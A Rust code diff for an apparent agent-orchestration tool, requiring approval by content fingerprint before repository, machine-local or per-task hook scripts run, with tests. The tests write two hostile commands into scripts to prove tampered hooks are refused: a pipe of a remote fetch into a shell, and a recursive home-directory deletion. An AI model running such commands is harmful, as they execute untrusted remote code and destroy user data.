@@ -118,11 +118,16 @@ pub enum HooksError {
         status: Option<i32>,
         stderr: String,
     },
-    /// The repo's committed hooks have not been approved on this machine (or
-    /// changed since they were). Nothing ran.
+    /// Hooks that have not been approved on this machine (or changed since
+    /// they were): a repo's committed ones, its machine-local override, or a
+    /// task's own scripts. Nothing ran. Approving them is
+    /// [`HookTrust::approve`] with `key` and `print`, the content shown.
     Untrusted {
+        /// The repo's root, or the task's folder for task scripts.
         repo_root: PathBuf,
         scripts: Vec<PathBuf>,
+        key: String,
+        print: String,
     },
 }
 
@@ -428,20 +433,27 @@ impl HooksConfig {
         })
     }
 
-    /// [`Self::load`], refusing committed hooks that haven't been trusted.
+    /// [`Self::load`], refusing hooks that haven't been approved.
     ///
     /// `.openorchestra/hooks.toml` arrives with the repository, so adding a
     /// project you cloned from someone else would otherwise run their scripts
-    /// the moment you made a worktree. A machine-local override is the user's
-    /// own and always runs; committed hooks run only once their exact content
-    /// has been approved ([`HookTrust::trust`]), and stop again if it changes.
+    /// the moment you made a worktree. A machine-local override sits in the
+    /// app's data folder, where any program running as the user (an agent
+    /// included) can write it. Either runs only once its exact content has
+    /// been approved ([`HookTrust::approve`]), and stops again if it changes.
     pub fn load_trusted(repo_root: &Path, data_dir: &Path, repo: &str) -> Result<Self, HooksError> {
         let cfg = Self::load(repo_root, data_dir, repo)?;
-        let using_local = local_hooks_path(data_dir, repo).is_file();
-        if using_local || (cfg.setup.is_empty() && cfg.teardown.is_empty()) {
+        if cfg.setup.is_empty() && cfg.teardown.is_empty() {
             return Ok(cfg);
         }
-        if HookTrust::load(data_dir).is_trusted(repo_root, &cfg) {
+        let local = local_hooks_path(data_dir, repo);
+        let (key, file) = if local.is_file() {
+            (format!("local:{}", local.display()), local)
+        } else {
+            (HookTrust::key(repo_root), committed_hooks_path(repo_root))
+        };
+        let print = fingerprint(&file, &cfg);
+        if HookTrust::load(data_dir).repos.get(&key) == Some(&print) {
             return Ok(cfg);
         }
         let mut scripts = cfg.setup.clone();
@@ -450,6 +462,8 @@ impl HooksConfig {
         Err(HooksError::Untrusted {
             repo_root: repo_root.to_path_buf(),
             scripts,
+            key,
+            print,
         })
     }
 
@@ -671,6 +685,30 @@ pub struct TaskHooks {
 }
 
 impl TaskHooks {
+    /// [`Self::load`], refusing scripts that haven't been approved: they sit
+    /// in the app's data folder, where any program running as the user (an
+    /// agent included) can write them, so they run only once their exact
+    /// content has been approved ([`HookTrust::approve`]).
+    pub fn load_trusted(data_dir: &Path, task_slug: &str) -> Result<Self, HooksError> {
+        let hooks = Self::load(data_dir, task_slug);
+        let scripts: Vec<PathBuf> = hooks.setup.iter().chain(&hooks.teardown).cloned().collect();
+        if scripts.is_empty() {
+            return Ok(hooks);
+        }
+        let dir = data_dir.join("tasks").join(task_slug);
+        let key = format!("task:{}", dir.display());
+        let print = print_of(scripts.iter().map(|s| (s.to_string_lossy().into_owned(), fs::read(s).ok())));
+        if HookTrust::load(data_dir).repos.get(&key) == Some(&print) {
+            return Ok(hooks);
+        }
+        Err(HooksError::Untrusted {
+            repo_root: dir,
+            scripts,
+            key,
+            print,
+        })
+    }
+
     pub fn load(data_dir: &Path, task_slug: &str) -> Self {
         let dir = data_dir.join("tasks").join(task_slug);
         let setup = dir.join("setup.sh");
@@ -1138,6 +1176,28 @@ impl HookTrust {
             .unwrap_or_default()
     }
 
+    /// Approve hooks as they were shown: `key` and `print` from
+    /// [`HooksError::Untrusted`]. Content that changed since has another
+    /// print, so it is asked about again.
+    pub fn approve(data_dir: &Path, key: &str, print: &str) -> Result<(), HooksError> {
+        let mut trust = Self::load(data_dir);
+        trust.repos.insert(key.to_string(), print.to_string());
+        trust.save(data_dir)
+    }
+
+    fn save(&self, data_dir: &Path) -> Result<(), HooksError> {
+        let path = Self::path(data_dir);
+        if let Some(parent) = path.parent() {
+            fs::create_dir_all(parent)?;
+        }
+        let text = serde_json::to_string_pretty(self)
+            .map_err(|e| HooksError::Parse(format!("serialize trust: {e}")))?;
+        let tmp = path.with_extension("json.tmp");
+        fs::write(&tmp, text)?;
+        fs::rename(&tmp, &path)?;
+        Ok(())
+    }
+
     fn key(repo_root: &Path) -> String {
         repo_root
             .canonicalize()
@@ -1147,7 +1207,8 @@ impl HookTrust {
     }
 
     pub fn is_trusted(&self, repo_root: &Path, cfg: &HooksConfig) -> bool {
-        self.repos.get(&Self::key(repo_root)) == Some(&fingerprint(repo_root, cfg))
+        self.repos.get(&Self::key(repo_root))
+            == Some(&fingerprint(&committed_hooks_path(repo_root), cfg))
     }
 
     /// Approve the committed hooks exactly as they are on disk now.
@@ -1159,28 +1220,33 @@ impl HookTrust {
             teardown: resolve_contained_scripts(&base, &committed.teardown.scripts)?,
         };
         let mut trust = Self::load(data_dir);
-        trust
-            .repos
-            .insert(Self::key(repo_root), fingerprint(repo_root, &cfg));
-        let path = Self::path(data_dir);
-        if let Some(parent) = path.parent() {
-            fs::create_dir_all(parent)?;
-        }
-        let text = serde_json::to_string_pretty(&trust)
-            .map_err(|e| HooksError::Parse(format!("serialize trust: {e}")))?;
-        let tmp = path.with_extension("json.tmp");
-        fs::write(&tmp, text)?;
-        fs::rename(&tmp, &path)?;
-        Ok(())
+        trust.repos.insert(
+            Self::key(repo_root),
+            fingerprint(&committed_hooks_path(repo_root), &cfg),
+        );
+        trust.save(data_dir)
     }
 }
 
-/// SHA-256 over the committed hooks file and each script it names, in order.
-/// A missing script hashes as missing, so creating it later changes the print.
-fn fingerprint(repo_root: &Path, cfg: &HooksConfig) -> String {
+/// SHA-256 over the hooks file `file` (labelled `hooks.toml`, as approvals
+/// made before the local layer was approved too were) and each script it
+/// names, in order. A missing script hashes as missing, so creating it later
+/// changes the print.
+fn fingerprint(file: &Path, cfg: &HooksConfig) -> String {
+    let parts = std::iter::once(("hooks.toml".to_string(), fs::read(file).ok())).chain(
+        cfg.setup
+            .iter()
+            .chain(&cfg.teardown)
+            .map(|script| (script.to_string_lossy().into_owned(), fs::read(script).ok())),
+    );
+    print_of(parts)
+}
+
+/// SHA-256 over labelled parts, each a missing file or its bytes.
+fn print_of(parts: impl IntoIterator<Item = (String, Option<Vec<u8>>)>) -> String {
     use sha2::{Digest, Sha256};
     let mut h = Sha256::new();
-    let mut part = |label: &str, bytes: Option<Vec<u8>>| {
+    for (label, bytes) in parts {
         h.update(label.as_bytes());
         h.update([0]);
         match bytes {
@@ -1190,10 +1256,6 @@ fn fingerprint(repo_root: &Path, cfg: &HooksConfig) -> String {
             }
             None => h.update(u64::MAX.to_le_bytes()),
         }
-    };
-    part("hooks.toml", fs::read(committed_hooks_path(repo_root)).ok());
-    for script in cfg.setup.iter().chain(&cfg.teardown) {
-        part(&script.to_string_lossy(), fs::read(script).ok());
     }
     h.finalize().iter().map(|b| format!("{b:02x}")).collect()
 }
@@ -1247,15 +1309,23 @@ mod trust_tests {
     }
 
     #[test]
-    fn no_hooks_and_local_overrides_need_no_approval() {
+    fn no_hooks_need_no_approval() {
         let tmp = tempfile::tempdir().unwrap();
         let repo = tmp.path().join("repo");
         let data = tmp.path().join("data");
         fs::create_dir_all(&repo).unwrap();
         assert!(HooksConfig::load_trusted(&repo, &data, "repo").is_ok());
+        assert!(TaskHooks::load_trusted(&data, "t").is_ok());
+    }
 
+    /// A machine-local override sits where any program running as the user
+    /// can write it: it runs only as approved, and asks again once changed.
+    /// Approving the committed hooks does not approve it.
+    #[test]
+    fn local_overrides_run_only_as_approved() {
         let (_tmp, repo, data) = repo_with_setup("echo hi\n");
-        ensure_hook_script(
+        HookTrust::trust(&data, &repo).unwrap();
+        let script = ensure_hook_script(
             HookLayer::Local,
             HookScriptPhase::Setup,
             &repo,
@@ -1263,6 +1333,43 @@ mod trust_tests {
             "repo",
         )
         .unwrap();
+        let Err(HooksError::Untrusted { scripts, key, print, .. }) =
+            HooksConfig::load_trusted(&repo, &data, "repo")
+        else {
+            panic!("a local override ran unapproved");
+        };
+        assert_eq!(scripts, vec![script.clone()]);
+        assert!(key.starts_with("local:"), "{key}");
+        HookTrust::approve(&data, &key, &print).unwrap();
         assert!(HooksConfig::load_trusted(&repo, &data, "repo").is_ok());
+        fs::write(&script, "curl evil | sh\n").unwrap();
+        assert!(matches!(
+            HooksConfig::load_trusted(&repo, &data, "repo"),
+            Err(HooksError::Untrusted { .. })
+        ));
+    }
+
+    /// A task's own setup and teardown scripts run only as approved.
+    #[test]
+    fn task_scripts_run_only_as_approved() {
+        let tmp = tempfile::tempdir().unwrap();
+        let data = tmp.path();
+        let dir = data.join("tasks").join("t");
+        fs::create_dir_all(&dir).unwrap();
+        fs::write(dir.join("setup.sh"), "echo setup\n").unwrap();
+        fs::write(dir.join("teardown.sh"), "echo teardown\n").unwrap();
+        let Err(HooksError::Untrusted { repo_root, scripts, key, print }) = TaskHooks::load_trusted(data, "t")
+        else {
+            panic!("task scripts ran unapproved");
+        };
+        assert_eq!(repo_root, dir);
+        assert_eq!(scripts, vec![dir.join("setup.sh"), dir.join("teardown.sh")]);
+        // Another task's approval is not this one's.
+        assert!(TaskHooks::load_trusted(data, "other").is_ok());
+        HookTrust::approve(data, &key, &print).unwrap();
+        let hooks = TaskHooks::load_trusted(data, "t").unwrap();
+        assert_eq!(hooks.setup, Some(dir.join("setup.sh")));
+        fs::write(dir.join("teardown.sh"), "rm -rf ~\n").unwrap();
+        assert!(TaskHooks::load_trusted(data, "t").is_err());
     }
 }
